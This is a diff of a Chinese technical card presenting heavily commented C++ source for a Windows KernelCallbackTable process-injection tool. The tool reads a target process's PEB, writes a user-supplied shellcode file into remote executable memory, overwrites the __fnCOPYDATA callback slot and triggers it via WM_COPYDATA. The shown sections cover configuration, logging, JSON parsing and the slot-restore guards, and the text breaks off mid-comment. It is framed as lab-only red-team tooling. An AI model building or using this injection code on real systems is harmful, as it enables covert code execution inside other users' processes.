@@ -105,17 +105,33 @@
 条件：仅在隔离靶场运行；日志写到 `stderr`，需要留存时由调用方重定向到仅当前用户可读写的受控文件，用完删除，不提交入库；每行一个完整 JSON 对象，可用 `jq -c .` 校验。
 检测/噪声：日志是本程序自产记录，不是系统遥测；日志不含桩内容与凭据，但 `msg` 与扩展字段含 PID、PEB 地址、回调表地址、远程基址与窗口句柄，属于本机操作留痕；被重定向到文件时该文件的创建/写入由调用方 shell 触发。
 
-## 代码单元：完整可编译源码
+构建：`cl /nologo /EHsc /std:c++17 /utf-8 /W3 /O2 KernelCallbackTable注入.cpp kernel32.lib user32.lib`（MSVC 19.3x，VS 2022 17.x x64 开发者命令提示符；Windows SDK 10.0.22621；输出 `KernelCallbackTable注入.exe`，编译产物不提交；运行前先 `--selftest` 做离线自检）。
 
-以下单文件源码实现配置合并、版本与布局核对、PEB/回调表读取、桩写入、槽位覆写、带超时的 `WM_COPYDATA` 触发以及原槽位恢复与资源清理：
+## 代码单元
+
+源码按职责分为 10 段，下方每段依次给出解析、代码块与条件/检测说明；各段按源码顺序拼合（去掉各块首行段标注注释）即得 `KernelCallbackTable注入.cpp`。
+
+### 1. 编译前提、配置结构与 ntdll 原生 API 声明
+
+本段给出 `KernelCallbackTable注入.cpp` 的编译前提、头文件、匿名命名空间内的配置结构体、退出码与 NTSTATUS 常量、x64 `PROCESS_BASIC_INFORMATION` 布局断言以及四个 ntdll 导出原型。它只做编译期声明，不执行系统调用；五项构建号与布局偏移均无默认值，缺任一项在配置合并阶段退出 3（`E_VERIFY`）。
 
 ```cpp
+// KernelCallbackTable注入.cpp 第 1/10 段：编译前提、配置结构与 ntdll 原生 API 声明
+// KernelCallbackTable 注入 — R-C2X-27；仅限已授权隔离靶场与自建带消息循环的 GUI 测试进程。
+// 依赖 Windows SDK 10.0.22621 / MSVC 19.3x x64；kernel32.lib、user32.lib；
+// ntdll 原生导出运行时解析，签名与结构布局须按目标构建号核对。
+// 编译：cl /nologo /EHsc /std:c++17 /utf-8 /W3 /O2 KernelCallbackTable注入.cpp kernel32.lib user32.lib
+// WIN32_LEAN_AND_MEAN 裁剪 windows.h 冗余头；_WIN32_WINNT=0x0A00 启用 Win10 接口
+// （IsWow64Process2、QueryFullProcessImageNameW）；UNICODE/_UNICODE 保证宽字符 API 映射。
 #define WIN32_LEAN_AND_MEAN
 #ifndef _WIN32_WINNT
 #define _WIN32_WINNT 0x0A00
 #endif
 #define UNICODE
 #define _UNICODE
+// windows.h/winnt.h 提供 Win32 API、NTSTATUS 与 RTL_OSVERSIONINFOW；tlhelp32.h 提供模块快照。
+// 标准库分别提供大小写转换、定宽整数、控制台/日志写、环境变量与字符串数值转换、
+// 时间结构、宽字符小写、文件读取、JSON 字段 map、字符串与字节缓冲。
 #include <windows.h>
 #include <winnt.h>
 #include <tlhelp32.h>
@@ -131,11 +147,11 @@
 #include <map>
 #include <string>
 #include <vector>
+// 匿名命名空间：内部链接，避免污染全局符号；所有实现仅本翻译单元可见。
 namespace {
-// ===== 1) 集中配置：目标构建号与结构布局 =====
-// 不硬编码任何 PEB/参数/槽位偏移；五项必须由 命令行 > CSKF_* > JSON
-// 提供，且来自目标版本符号/调试器复核。缺任一 -> 退出 3 (E_VERIFY)，
-// 构建号与本机不符 -> 退出 3 (E_VERSION)。
+// LayoutConfig：五项必须经目标构建号符号/调试器复核的布局值，全部无编译期默认值。
+// 对应命令行 > CSKF_* > JSON 四层注入；Complete() 判断五项是否都有显式来源，
+// 缺任一项由 MergeConfig 记 layout.unverified 并退出 3（E_VERIFY），不回退硬编码。
 struct LayoutConfig {
     uint32_t buildNumber = 0;          // 目标 Windows 构建号
     uint32_t pebParamsOffset = 0;      // PEB 内 ProcessParameters 指针偏移
@@ -144,8 +160,12 @@ struct LayoutConfig {
     uint32_t copyDataSlotIndex = 0;    // __fnCOPYDATA 槽位索引
     bool buildNumberSet = false, pebParamsOffsetSet = false, pebCallbackOffsetSet = false;
     bool paramsCallbackOffsetSet = false, copyDataSlotIndexSet = false;
+    // Complete：五项显式来源标记全部为真才允许继续；防止把未核实的 0 当有效布局使用。
     bool Complete() const { return buildNumberSet && pebParamsOffsetSet && pebCallbackOffsetSet && paramsCallbackOffsetSet && copyDataSlotIndexSet; }
 };
+// Config：四层配置合并后的运行选项。targetPid/shellcodeFile 为 D02 必填占位符；
+// configFile/logLevel 可用编译期默认宏或 D02 默认值；labRoot 为可选路径前缀护栏；
+// timeoutMs 用于 SendMessageTimeoutW，selfTest/help 对应同名开关。
 struct Config {
     uint32_t targetPid = 0;            // <TARGET_PID>，必填
     std::string shellcodeFile;         // <SHELLCODE_FILE>，必填
@@ -156,82 +176,118 @@ struct Config {
     uint32_t timeoutMs = 5000;         // SendMessageTimeoutW 超时
     bool selfTest = false, help = false;
 };
+// 退出码常量：0 成功、1 参数/目标未找到、2 运行期失败或超时、3 校验/版本不符、4 权限被拒。
 constexpr int kExitOk = 0, kExitArg = 1, kExitNet = 2, kExitVerify = 3, kExitPerm = 4;
+// NTSTATUS 常量：成功与常见失败码，取自 WDK/NTSTATUS 公开值，用于日志命名与退出码归类。
 constexpr NTSTATUS kStatusSuccess = 0x00000000L, kStatusInfoLengthMismatch = static_cast<NTSTATUS>(0xC0000004L);
 constexpr NTSTATUS kStatusAccessDenied = static_cast<NTSTATUS>(0xC0000022L), kStatusInvalidHandle = static_cast<NTSTATUS>(0xC0000008L);
 constexpr NTSTATUS kStatusInvalidParameter = static_cast<NTSTATUS>(0xC000000DL), kStatusNoMemory = static_cast<NTSTATUS>(0xC0000017L);
 constexpr NTSTATUS kStatusPartialCopy = static_cast<NTSTATUS>(0x8000000DL), kStatusProcessTerminating = static_cast<NTSTATUS>(0xC000010AL);
+// 远程读取窗口：0x200 覆盖 x64 PEB 常用字段（含 +0x20/+0x58 通用偏移），
+// 0x600 覆盖 RTL_USER_PROCESS_PARAMETERS 常用偏移；实际读取偏移由配置提供。
 constexpr SIZE_T kPebReadSize = 0x200;      // 覆盖 x64 PEB 常用字段（含 +0x20/+0x58）
 constexpr SIZE_T kParamsReadSize = 0x600;   // 覆盖 RTL_USER_PROCESS_PARAMETERS 常用偏移
+// kMaxTableBytes 为回调表读取上限 64 KiB（对应 slotIndex <= 8191）；
+// kMaxPayloadBytes 为 D02 <SHELLCODE_FILE> 上限 16 MiB，下限 1 B。
 constexpr SIZE_T kMaxTableBytes = 64 * 1024;
 constexpr SIZE_T kMaxPayloadBytes = 16 * 1024 * 1024; // D02：1 B–16 MiB
-// NtQueryInformationProcess(ProcessBasicInformation=0) 的 x64 布局 48 字节。
-// 误用 32 位 24 字节定义会让 PebBaseAddress 错位或返回长度不匹配。
+// ProcessBasicInformationX64：NtQueryInformationProcess(ProcessBasicInformation=0) 的 x64 布局 48 字节，
+// PebBaseAddress 在 +0x08；误用 32 位 24 字节定义会错位或返回 STATUS_INFO_LENGTH_MISMATCH。
 struct ProcessBasicInformationX64 {
     NTSTATUS ExitStatus; ULONG Reserved0;
     ULONG_PTR PebBaseAddress; ULONG_PTR AffinityMask;
     LONG BasePriority; ULONG Reserved1;
     ULONG_PTR UniqueProcessId; ULONG_PTR InheritedFromUniqueProcessId;
 };
+// 编译期断言：布局偏离 48 字节时直接编译失败，防止误用 32 位结构定义。
 static_assert(sizeof(ProcessBasicInformationX64) == 48, "x64 PBI must be 48 bytes");
+// 四个 ntdll 原生导出原型：前三个为 NTAPI 调用约定的查询/读/写，返回 NTSTATUS；
+// RtlGetVersion 读取系统版本，返回 0 表示成功。未链接 ntdll.lib，运行时 GetProcAddress 解析。
 using PNtQueryInformationProcess = NTSTATUS (NTAPI *)(HANDLE, ULONG, PVOID, ULONG, PULONG);
 using PNtReadVirtualMemory = NTSTATUS (NTAPI *)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
 using PNtWriteVirtualMemory = NTSTATUS (NTAPI *)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
 using PRtlGetVersion = LONG (NTAPI *)(PRTL_OSVERSIONINFOW);
+// NativeApi：汇总四个导出指针；任一为空即由 LoadNativeApi 返回 false，
+// 调用方按 E_VERIFY 退出 3，不打开目标进程。
 struct NativeApi {
     PNtQueryInformationProcess QueryInformationProcess = nullptr;
     PNtReadVirtualMemory ReadVirtualMemory = nullptr;
     PNtWriteVirtualMemory WriteVirtualMemory = nullptr;
     PRtlGetVersion RtlGetVersion = nullptr;
 };
+```
+条件：见卡头前提；本段另需按 C++17 与 Windows SDK 10.0.22621 以 MSVC 19.3x x64 编译；五项布局值无编译期默认，须由命令行、`CSKF_*` 环境变量或 JSON 显式提供且经目标版本符号/调试器复核。
+检测/噪声：无独立行为，随主流程（配置合并与主流程 Run）触发；本段仅有编译期声明与宏，不产生文件、进程或网络事件。
+
+### 2. JSON Lines 日志与错误码格式化
+
+本段实现 `stderr` 上的 JSON Lines 输出与错误码工具：按 `minLevel` 过滤，把 `msg`/`err` 转义后拼成 D02 第 4 节字段与数值型扩展字段，并用 `HexStatus`、`NtStatusName`、`RcFromNtStatus`、`RcFromWin32` 统一 NTSTATUS/Win32 编码与退出码归类。输入为事件名、级别、结果码与消息，输出为单行 JSON；`stderr` 写失败不改变程序退出码。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 2/10 段：JSON Lines 日志与错误码格式化
 // ===== 2) 日志：D02 JSON Lines，固定字段 + 卡内声明的扩展字段 =====
+// JsonEscape：把 msg/err/event 字节串转义为 JSON 字符串内容（不含外层引号）。
+// 输入任意字节串，返回转义结果；按 RFC 8259 转义引号、反斜杠与 C0 控制字符，
+// 其余字节（含 UTF-8 多字节序列）原样保留；不抛异常。
 std::string JsonEscape(const std::string& s) {
     std::string out;
-    for (unsigned char c : s) {
-        if (c == '"' || c == '\\') { out += '\\'; out += static_cast<char>(c); }
-        else if (c == '\n') out += "\\n";
-        else if (c == '\r') out += "\\r";
-        else if (c == '\t') out += "\\t";
-        else if (c < 0x20) { char b[8]; std::snprintf(b, sizeof(b), "\\u%04x", c); out += b; }
-        else out += static_cast<char>(c);
+    for (unsigned char c : s) {  // 按无符号字节遍历，避免高位字节被当作负字符
+        if (c == '"' || c == '\\') { out += '\\'; out += static_cast<char>(c); }  // 双引号与反斜杠前补反斜杠
+        else if (c == '\n') out += "\\n";  // 换行转义为 \n
+        else if (c == '\r') out += "\\r";  // 回车转义为 \r
+        else if (c == '\t') out += "\\t";  // 制表符转义为 \t
+        else if (c < 0x20) { char b[8]; std::snprintf(b, sizeof(b), "\\u%04x", c); out += b; }  // 其余 C0 控制字符转成 \u00xx
+        else out += static_cast<char>(c);  // 可打印字节与 UTF-8 多字节原样保留
     }
     return out;
 }
+// UtcNowIso：生成 D02 的 RFC 3339 UTC 毫秒时间戳 YYYY-MM-DDTHH:MM:SS.mmmZ。
+// 输入为系统精确文件时间，返回带 Z 后缀的字符串；减去 1601→1970 的 100ns 偏移后转 UTC 日历。
+// 固定 UTC，不依赖本地时区；_gmtime64_s 失败概率极低，不设回退。
 std::string UtcNowIso() {
     FILETIME ft{}; GetSystemTimePreciseAsFileTime(&ft); // UTC 100ns 自 1601-01-01
-    ULARGE_INTEGER u{}; u.LowPart = ft.dwLowDateTime; u.HighPart = ft.dwHighDateTime;
-    long long ms = static_cast<long long>(u.QuadPart) / 10000LL - 11644473600000LL;
-    long long sec = ms / 1000; int msec = static_cast<int>(ms % 1000);
-    tm utc{}; _gmtime64_s(&utc, &sec);
+    ULARGE_INTEGER u{}; u.LowPart = ft.dwLowDateTime; u.HighPart = ft.dwHighDateTime;  // 合并高低 32 位为 64 位计数
+    long long ms = static_cast<long long>(u.QuadPart) / 10000LL - 11644473600000LL;  // 100ns→ms 并减去 epochs 差（11644473600000 ms）
+    long long sec = ms / 1000; int msec = static_cast<int>(ms % 1000);  // 拆分为秒与秒内毫秒
+    tm utc{}; _gmtime64_s(&utc, &sec);  // 转 UTC 日历字段；年份需 +1900、月份需 +1
     char buf[64];
     std::snprintf(buf, sizeof(buf), "%04d-%02d-%02dT%02d:%02d:%02d.%03dZ",
                   utc.tm_year + 1900, utc.tm_mon + 1, utc.tm_mday,
-                  utc.tm_hour, utc.tm_min, utc.tm_sec, msec);
+                  utc.tm_hour, utc.tm_min, utc.tm_sec, msec);  // 毫秒按三位补零输出
     return buf;
 }
+// LogLevel：D02 日志级别枚举，数值越小越详细，用于与 Logger::minLevel 比较。
 enum LogLevel { kDebug = 0, kInfo = 1, kWarn = 2, kError = 3 };
+// Logger：日志阈值与输出器。minLevel 在配置合并成功后由 cfg.logLevel 覆盖；
+// Emit 无返回值，低于阈值时直接丢弃，stderr 写失败不改变程序退出码。
 struct Logger {
     int minLevel = kInfo;
+    // Emit：向 stderr 输出一行 JSON Lines。输入 level（0..3）、event、rc（0..4）、
+    // msg（截断到 256 字符）、可选 err（非空才写，同样截断）与 extra（调用方构造的数值型扩展字段）；
+    // 无返回值；component 固定 kctinject，session_id/task_id 为空串。
     void Emit(int level, const char* event, int rc, const std::string& msg,
               const std::string& err = "", const std::string& extra = "") const {
-        if (level < minLevel) return;
-        static const char* kNames[] = {"DEBUG", "INFO", "WARN", "ERROR"};
+        if (level < minLevel) return;  // 级别过滤：低于阈值的日志不输出
+        static const char* kNames[] = {"DEBUG", "INFO", "WARN", "ERROR"};  // 级别名表，按枚举值索引
         std::string line = "{\"ts\":\"" + UtcNowIso() + "\",\"level\":\"" + kNames[level] +
             "\",\"component\":\"kctinject\",\"event\":\"" + JsonEscape(event) +
             "\",\"session_id\":\"\",\"task_id\":\"\",\"rc\":" + std::to_string(rc) +
-            ",\"msg\":\"" + JsonEscape(msg.substr(0, 256)) + "\"";
-        if (!err.empty()) line += ",\"err\":\"" + JsonEscape(err.substr(0, 256)) + "\"";
+            ",\"msg\":\"" + JsonEscape(msg.substr(0, 256)) + "\"";  // 固定字段按 D02 顺序拼接，限制单条长度
+        if (!err.empty()) line += ",\"err\":\"" + JsonEscape(err.substr(0, 256)) + "\"";  // 可选 err 非空才追加并转义
         if (!extra.empty()) line += "," + extra; // 调用方构造的数值型扩展字段
-        line += "}\n";
-        std::fputs(line.c_str(), stderr); std::fflush(stderr);
+        line += "}\n";  // 结束对象并补换行，保证一行一条 JSON
+        std::fputs(line.c_str(), stderr); std::fflush(stderr);  // 写 stderr 并立即刷新，重定向时实时落盘
     }
 };
+// NumField：把数值型扩展字段格式化为 "name":value（不含外层花括号），供 Logger::Emit 的 extra 使用。
 std::string NumField(const char* name, unsigned long long value) {
     return std::string("\"") + name + "\":" + std::to_string(value);
 }
+// HexStatus：把 NTSTATUS 按 32 位无符号十六进制输出为 0xXXXXXXXX，保留原始失败码供排查。
 std::string HexStatus(NTSTATUS st) {
     char b[24]; std::snprintf(b, sizeof(b), "0x%08X", static_cast<unsigned int>(st)); return b;
 }
+// NtStatusName：把已知 NTSTATUS 映射为符号名；未列入的返回 UNKNOWN_NTSTATUS，不改变退出码归类。
 const char* NtStatusName(NTSTATUS st) {
     if (st == kStatusSuccess) return "STATUS_SUCCESS";
     if (st == kStatusInfoLengthMismatch) return "STATUS_INFO_LENGTH_MISMATCH";
@@ -243,89 +299,115 @@ const char* NtStatusName(NTSTATUS st) {
     if (st == kStatusProcessTerminating) return "STATUS_PROCESS_IS_TERMINATING";
     return "UNKNOWN_NTSTATUS";
 }
+// RcFromNtStatus：把失败 NTSTATUS 归类为 D02 退出码：ACCESS_DENIED 归 4（E_PERM），
+// INVALID_HANDLE/PROCESS_IS_TERMINATING/NO_MEMORY 归 2（E_INTERNAL），其余归 3（E_VERIFY）。
 int RcFromNtStatus(NTSTATUS st) {
     if (st == kStatusAccessDenied) return kExitPerm;
     if (st == kStatusInvalidHandle || st == kStatusProcessTerminating || st == kStatusNoMemory) return kExitNet;
     return kExitVerify; // INVALID_PARAMETER / PARTIAL_COPY / INFO_LENGTH_MISMATCH 等
 }
+// RcFromWin32：把 Win32 错误码归类为 D02 退出码：ACCESS_DENIED 归 4，
+// 参数/路径类归 1，超时与其他运行期错误归 2。
 int RcFromWin32(DWORD e) {
     if (e == ERROR_ACCESS_DENIED) return kExitPerm;
     if (e == ERROR_INVALID_PARAMETER || e == ERROR_FILE_NOT_FOUND || e == ERROR_PATH_NOT_FOUND) return kExitArg;
     if (e == ERROR_TIMEOUT) return kExitNet;
     return kExitNet;
 }
+```
+条件：见卡头前提；本段另需 `stderr` 可写（重定向到文件时由调用方放在仅当前用户可读写的隔离目录，测试后删除）。
+检测/噪声：日志为本程序自产记录，不是系统遥测；不含桩内容与凭据，但 `msg` 与扩展字段含 PID、地址与句柄，属本机操作留痕；写文件由调用方 shell 触发。
+
+### 3. 最小扁平 JSON 解析与基础值转换
+
+本段提供 `ParseJsonObject` 与 `ParseUint32`、`ParseLogLevel`、`GetEnv`：解析器只接受 1 MiB 内、无 BOM 的扁平 JSON 对象（字符串/数字/布尔），拒绝嵌套、`\u` 转义与重复键，输出 `JsonObject` 供后续类型校验。语法或值转换失败分别返回 `E_JSON`/`E_VERIFY`，由 `MergeConfig` 记 `fatal` 退出 3，环境变量非法值同样退出 3。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 3/10 段：最小扁平 JSON 解析与基础值转换
 // ===== 3) 最小扁平 JSON 对象解析（字符串/数字/布尔，拒绝 BOM、嵌套、\u、重复键） =====
+// JsonValue：扁平 JSON 字段值的表示。text 保存原始文本（字符串已解码），
+// isString/isNumber/isBool 标记类型，供 MergeConfig 做字段类型校验（不符归 E_VERIFY）。
 struct JsonValue { std::string text; bool isString = false, isNumber = false, isBool = false; };
+// JsonObject：顶层字段表，按字典序保存；不接受嵌套对象/数组与 \u 转义。
 using JsonObject = std::map<std::string, JsonValue>;
+// ParseJsonObject：把配置文本解析为扁平 JsonObject。输入 s 与输出 out、err；返回 true 表示语法有效。
+// 失败分支：超 1 MiB、UTF-8 BOM、顶层非对象、非法键/值、重复键、嵌套或尾随内容均写 E_JSON 原因并返回 false。
 bool ParseJsonObject(const std::string& s, JsonObject& out, std::string& err) {
-    if (s.size() > 1024 * 1024) { err = "E_JSON: config exceeds 1 MiB"; return false; }
+    if (s.size() > 1024 * 1024) { err = "E_JSON: config exceeds 1 MiB"; return false; }  // D02 配置文件上限 1 MiB
     if (s.size() >= 3 && static_cast<unsigned char>(s[0]) == 0xEF && static_cast<unsigned char>(s[1]) == 0xBB && static_cast<unsigned char>(s[2]) == 0xBF) {
-        err = "E_JSON: UTF-8 BOM"; return false;
+        err = "E_JSON: UTF-8 BOM"; return false;  // 拒绝 EF BB BF BOM，只接受 UTF-8 无 BOM
     }
-    size_t i = 0;
+    size_t i = 0;  // 单遍扫描位置
+    // SkipWs lambda：跳过 JSON 允许的四种空白（空格、制表、回车、换行），不改动其他字符。
     auto SkipWs = [&]() { while (i < s.size() && (s[i] == ' ' || s[i] == '\t' || s[i] == '\r' || s[i] == '\n')) ++i; };
+    // ParseStr lambda：解析双引号字符串并解码简单转义（\\、\"、\/、\n、\r、\t）到 val。
+    // 返回 false 表示起始引号缺失、未转义控制字符、非法转义、不支持 \u 或字符串未闭合。
     auto ParseStr = [&](std::string& val) -> bool {
-        if (i >= s.size() || s[i++] != '"') return false;
-        val.clear();
+        if (i >= s.size() || s[i++] != '"') return false;  // 起始必须是双引号
+        val.clear();  // 清空输出，避免残留旧值
         while (i < s.size()) {
-            unsigned char c = static_cast<unsigned char>(s[i++]);
-            if (c == '"') return true;
-            if (c < 0x20) return false;
+            unsigned char c = static_cast<unsigned char>(s[i++]);  // 逐字节读取并前移
+            if (c == '"') return true;  // 未转义引号结束字符串
+            if (c < 0x20) return false;  // 未转义控制字符违反 RFC 8259
             if (c == '\\') {
-                if (i >= s.size()) return false;
-                char e = s[i++];
-                if (e == '\\' || e == '"' || e == '/') val += e;
-                else if (e == 'n') val += '\n';
-                else if (e == 'r') val += '\r';
-                else if (e == 't') val += '\t';
+                if (i >= s.size()) return false;  // 反斜杠后缺字符：截断转义
+                char e = s[i++];  // 取转义类型字符
+                if (e == '\\' || e == '"' || e == '/') val += e;  // 简单单字符转义原样写入
+                else if (e == 'n') val += '\n';  // n 转换行
+                else if (e == 'r') val += '\r';  // r 转回车
+                else if (e == 't') val += '\t';  // t 转制表符
                 else return false; // 不支持 \u 转义
-            } else val += static_cast<char>(c);
+            } else val += static_cast<char>(c);  // 普通字节（含 UTF-8 多字节）原样写入
         }
-        return false;
+        return false;  // 文本耗尽仍未闭合引号
     };
+    SkipWs();  // 跳过对象前的空白
+    if (i >= s.size() || s[i++] != '{') { err = "E_JSON: top level is not object"; return false; }  // 顶层必须为对象
     SkipWs();
-    if (i >= s.size() || s[i++] != '{') { err = "E_JSON: top level is not object"; return false; }
-    SkipWs();
-    if (i < s.size() && s[i] == '}') return ++i == s.size();
+    if (i < s.size() && s[i] == '}') return ++i == s.size();  // 空对象 {} 仅允许后跟空白或结束
     while (i < s.size()) {
         std::string key; JsonValue v;
-        if (!ParseStr(key)) { err = "E_JSON: invalid key"; return false; }
+        if (!ParseStr(key)) { err = "E_JSON: invalid key"; return false; }  // 键必须是合法字符串
         SkipWs();
-        if (i >= s.size() || s[i++] != ':') { err = "E_JSON: missing colon"; return false; }
+        if (i >= s.size() || s[i++] != ':') { err = "E_JSON: missing colon"; return false; }  // 键值之间必须有冒号
         SkipWs();
         if (i < s.size() && s[i] == '"') {
-            if (!ParseStr(v.text)) { err = "E_JSON: invalid string"; return false; }
+            if (!ParseStr(v.text)) { err = "E_JSON: invalid string"; return false; }  // 字符串值：解码后标记 str
             v.isString = true;
         } else if (i < s.size() && (std::isdigit(static_cast<unsigned char>(s[i])) || s[i] == '-')) {
-            size_t beg = i;
-            if (s[i] == '-') ++i;
-            while (i < s.size() && std::isdigit(static_cast<unsigned char>(s[i]))) ++i;
-            if (i < s.size() && s[i] == '.') { ++i; while (i < s.size() && std::isdigit(static_cast<unsigned char>(s[i]))) ++i; }
-            v.text = s.substr(beg, i - beg); v.isNumber = true;
+            size_t beg = i;  // 记录数字词法起点
+            if (s[i] == '-') ++i;  // 可选负号
+            while (i < s.size() && std::isdigit(static_cast<unsigned char>(s[i]))) ++i;  // 整数部分
+            if (i < s.size() && s[i] == '.') { ++i; while (i < s.size() && std::isdigit(static_cast<unsigned char>(s[i]))) ++i; }  // 可选小数部分
+            v.text = s.substr(beg, i - beg); v.isNumber = true;  // 保留文本供 ParseUint32 判非负整数
         } else if (s.compare(i, 4, "true") == 0) { v.text = "true"; v.isBool = true; i += 4; }
         else if (s.compare(i, 5, "false") == 0) { v.text = "false"; v.isBool = true; i += 5; }
-        else { err = "E_JSON: nested or unsupported value"; return false; }
-        if (out.count(key)) { err = "E_JSON: duplicate key"; return false; }
+        else { err = "E_JSON: nested or unsupported value"; return false; }  // 拒绝对象/数组/null 等嵌套或不支持值
+        if (out.count(key)) { err = "E_JSON: duplicate key"; return false; }  // 重复键按 E_JSON 拒绝
         out[key] = v;
         SkipWs();
-        if (i < s.size() && s[i] == ',') { ++i; SkipWs(); continue; }
-        if (i < s.size() && s[i] == '}') { ++i; break; }
-        err = "E_JSON: missing comma or brace"; return false;
+        if (i < s.size() && s[i] == ',') { ++i; SkipWs(); continue; }  // 逗号后继续读取下一对
+        if (i < s.size() && s[i] == '}') { ++i; break; }  // 右花括号结束对象
+        err = "E_JSON: missing comma or brace"; return false;  // 非逗号也非右花括号即语法错
     }
     SkipWs();
-    if (i != s.size()) { err = "E_JSON: trailing content"; return false; }
-    return true;
+    if (i != s.size()) { err = "E_JSON: trailing content"; return false; }  // 对象后只允许空白
+    return true;  // 全部字段解析完成
 }
+// ParseUint32：把十进制无符号文本解析为 uint32_t。输入 t、输出 v；
+// 返回 false 表示空串、超 10 位、带正负号、含非数字或超过 0xFFFFFFFF，调用方据此归 E_ARG/E_VERIFY。
 bool ParseUint32(const std::string& t, uint32_t& v) {
-    if (t.empty() || t.size() > 10 || t[0] == '-' || t[0] == '+') return false;
-    unsigned long long acc = 0;
+    if (t.empty() || t.size() > 10 || t[0] == '-' || t[0] == '+') return false;  // 拒绝空串、超长与显式符号
+    unsigned long long acc = 0;  // 用 64 位累加以检测 32 位溢出
     for (char c : t) {
-        if (!std::isdigit(static_cast<unsigned char>(c))) return false;
+        if (!std::isdigit(static_cast<unsigned char>(c))) return false;  // 只接受纯十进制数字
         acc = acc * 10 + static_cast<unsigned int>(c - '0');
-        if (acc > 0xFFFFFFFFULL) return false;
+        if (acc > 0xFFFFFFFFULL) return false;  // 超过 uint32_t 上限即失败
     }
-    v = static_cast<uint32_t>(acc); return true;
+    v = static_cast<uint32_t>(acc); return true;  // 写入结果
 }
+// ParseLogLevel：把级别名 DEBUG/INFO/WARN/ERROR 转为 0..3 并写入 level；
+// 无法识别返回 false，命令行归 E_ARG、JSON/环境归 E_VERIFY。
 bool ParseLogLevel(const std::string& v, int& level) {
     if (v == "DEBUG") { level = kDebug; return true; }
     if (v == "INFO") { level = kInfo; return true; }
@@ -333,111 +415,171 @@ bool ParseLogLevel(const std::string& v, int& level) {
     if (v == "ERROR") { level = kError; return true; }
     return false;
 }
+// GetEnv：读取非空环境变量到 v。输入变量名，返回 true 表示变量存在且非空；
+// 空串或未设置返回 false（D02：空环境变量不覆盖下层配置）。
 bool GetEnv(const char* name, std::string& v) {
     const char* p = std::getenv(name);
-    if (!p || !*p) return false;
+    if (!p || !*p) return false;  // 未设置或空串都视为未提供
     v = p; return true;
 }
+```
+条件：见卡头前提；本段另需输入文本已由 `MergeConfig` 限制在 1 MiB 内且为 UTF-8 无 BOM；解析器仅支持扁平对象与简单转义。
+检测/噪声：无独立行为，随主流程（配置合并 MergeConfig）触发；纯内存解析不产生文件或进程事件。
+
+### 4. RAII 守卫与目标映像/模块/窗口护栏
+
+本段定义三类 RAII 守卫（`HandleGuard`、`RemoteMemGuard`、`SlotRestoreGuard`），析构顺序保证先恢复槽位、再释放远程页、最后关闭句柄；随后给出系统关键映像名黑名单、规范用户态地址校验、`user32.dll` 模块区间校验与 `EnumWindows` 顶层窗口定位。只读查询失败按保守拒绝返回 `false`，由调用方退出 1/3，不对目标执行写入。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 4/10 段：RAII 守卫与目标映像/模块/窗口护栏
 // ===== 4) RAII 守卫：析构顺序为先恢复槽位、再释放远程页、最后关句柄 =====
+// HandleGuard：进程或模块快照句柄的独占守卫，析构时关闭有效句柄；禁止拷贝避免重复关闭。
 struct HandleGuard {
     HANDLE h;
     explicit HandleGuard(HANDLE x) : h(x) {}
-    ~HandleGuard() { if (h && h != INVALID_HANDLE_VALUE) CloseHandle(h); }
+    ~HandleGuard() { if (h && h != INVALID_HANDLE_VALUE) CloseHandle(h); }  // 排除空句柄与 INVALID_HANDLE_VALUE
     HandleGuard(const HandleGuard&) = delete;
     HandleGuard& operator=(const HandleGuard&) = delete;
 };
+// RemoteMemGuard：远程可执行页守卫。armed 为真且 base/hProc 有效时析构调用
+// VirtualFreeEx(MEM_RELEASE)；超时或恢复失败路径显式置 armed=false，有意保留远程页。
 struct RemoteMemGuard {
     HANDLE hProc; PVOID base; bool armed;
-    ~RemoteMemGuard() { if (armed && base && hProc) VirtualFreeEx(hProc, base, 0, MEM_RELEASE); }
+    ~RemoteMemGuard() { if (armed && base && hProc) VirtualFreeEx(hProc, base, 0, MEM_RELEASE); }  // MEM_RELEASE 时 dwSize 必须为 0
 };
+// SlotRestoreGuard：回调槽位恢复守卫，持有写回原指针所需句柄、函数指针、槽位地址与原值。
+// armed 由覆写成功后置位；Restore 写回原指针并读回校验，失败时保持页不被释放以防悬空回调。
 struct SlotRestoreGuard {
     HANDLE hProc; PNtWriteVirtualMemory pWrite; PNtReadVirtualMemory pRead;
     PVOID slotAddr; ULONG_PTR original; bool armed = false;
+    // Restore：写回原槽位指针并读回校验。输入 log 与 pid，返回 true 表示恢复且校验一致；
+    // 写回失败/短写记 slot.restore_fail，读回不符记 slot.restore_verify_fail，均返回 false；
+    // armed 为 false（覆写未成功）时视为无需恢复并直接返回 true。
     bool Restore(const Logger& log, uint32_t pid) {
-        if (!armed) return true;
+        if (!armed) return true;  // 尚未启用守卫（覆写未成功）时无需恢复
         SIZE_T written = 0;
-        NTSTATUS st = pWrite(hProc, slotAddr, &original, sizeof(ULONG_PTR), &written);
+        NTSTATUS st = pWrite(hProc, slotAddr, &original, sizeof(ULONG_PTR), &written);  // 写回原 8 字节函数指针
         if (!NT_SUCCESS(st) || written != sizeof(ULONG_PTR)) {
             log.Emit(kError, "slot.restore_fail", RcFromNtStatus(st), "restore original callback slot failed", std::string("E_NTSTATUS: ") + NtStatusName(st) + " " + HexStatus(st), NumField("pid", pid) + "," + NumField("nt_status", static_cast<unsigned int>(st)));
             armed = false; return false; // 不释放远程页，避免目标后续回调悬空
         }
         ULONG_PTR readBack = 0; SIZE_T got = 0;
-        st = pRead(hProc, slotAddr, &readBack, sizeof(ULONG_PTR), &got);
-        bool ok = NT_SUCCESS(st) && got == sizeof(ULONG_PTR) && readBack == original;
+        st = pRead(hProc, slotAddr, &readBack, sizeof(ULONG_PTR), &got);  // 读回槽位做一致性校验
+        bool ok = NT_SUCCESS(st) && got == sizeof(ULONG_PTR) && readBack == original;  // 成功、读满 8 字节且等于原值
         log.Emit(ok ? kInfo : kError, ok ? "slot.restored" : "slot.restore_verify_fail", ok ? kExitOk : kExitVerify, ok ? "original callback pointer restored and verified" : "restore read-back mismatch", "", NumField("pid", pid) + "," + NumField("slot_original", static_cast<unsigned long long>(original)));
-        armed = false; return ok;
+        armed = false; return ok;  // 无论校验成败都解除守卫，避免析构重复写
     }
 };
 // ===== 5) 护栏、模块与窗口查询 =====
+// IsBlockedImage：按小写映像文件名拒绝系统关键进程（System/Registry/MemCompression 与
